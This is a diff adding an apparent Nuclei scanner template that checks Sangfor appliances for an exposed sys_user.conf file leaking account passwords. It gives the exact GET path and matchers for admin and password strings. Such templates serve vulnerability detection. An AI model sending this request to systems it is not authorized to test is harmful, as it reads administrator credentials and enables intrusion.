@@ -1,0 +1,26 @@
+id: sangfor-sysuser-conf
+info:
+  name: Sangfor Application sys_user.conf Account Password Leakage
+  severity: high
+  tags:
+  - lfi
+  - sangfor
+  - exposure
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/tmp/updateme/sinfor/ad/sys/sys_user.conf'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - 'true'
+    - admin
+    - "\u5BC6\u7801"
+    - <?xml version=
+  - type: status
+    status:
+    - 200
